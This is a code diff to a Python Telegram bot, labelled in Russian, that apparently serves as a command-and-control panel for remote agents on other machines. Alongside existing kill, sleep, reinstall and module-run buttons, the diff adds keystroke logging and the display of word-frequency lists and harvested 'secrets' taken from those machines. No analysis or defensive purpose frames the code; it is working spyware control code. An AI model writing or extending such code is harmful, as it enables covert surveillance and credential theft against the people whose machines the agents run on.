@@ -78,6 +78,7 @@ class Bot:
             [btn("⚙️ kill PID", f"kill:{aid}"), btn("📦 Модули", f"mods:{aid}")],
             [btn("😴 Сон", f"sleep:{aid}"), btn("🔁 Переустановить", f"install:{aid}")],
             [btn("▶️ Запустить модуль", f"run:{aid}")],
+            [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
         ])
 
     # ---------- служебное ----------
@@ -195,6 +196,18 @@ class Bot:
                 + (f"  ❌ {m.get('error')}" if m.get("error") else "")
                 for m in rows
             )
+        if isinstance(parsed, dict) and ("words" in parsed or "secrets" in parsed):
+            lines = []
+            if (st := parsed.get("log")) and isinstance(st, dict):
+                lines.append(("⌨️ активен" if st.get("running") else "⌨️ выключен") + f" · {st.get('bytes', 0)} Б")
+            if w := parsed.get("words"):
+                lines.append("  ".join(f"{x['word']}×{x['count']}" for x in w[:40]))
+            if sec := parsed.get("secrets"):
+                lines.append("🔑 " + "\n🔑 ".join(dict.fromkeys(sec))[:2000])
+            return "\n".join(lines) or "пусто"
+        if isinstance(parsed, dict) and "tail" in parsed:
+            tail = parsed.pop("tail")
+            return "\n".join(str(x) for x in parsed.values()) + "\n\n" + tail[-3000:]
         if isinstance(parsed, str):
             return parsed
         return json.dumps(parsed, ensure_ascii=False, indent=2)
@@ -323,6 +336,14 @@ class Bot:
         ACTIVE["mode"] = None
         secs = msg.text.strip() or "60"
         await self.run_task(msg, agent_id, "sleep", secs, label=f"😴 сон {secs}с")
+
+    async def cb_keys(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
+
+    async def cb_stem(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "stem", label="🧠 слова")
 
     async def cb_mods(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -559,6 +580,8 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("sleep:"))(bot.cb_sleep)
     r.callback_query(F.data.startswith("install:"))(bot.cb_install)
     r.callback_query(F.data.startswith("run:"))(bot.cb_run)
+    r.callback_query(F.data.startswith("keys:"))(bot.cb_keys)
+    r.callback_query(F.data.startswith("stem:"))(bot.cb_stem)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
     return r
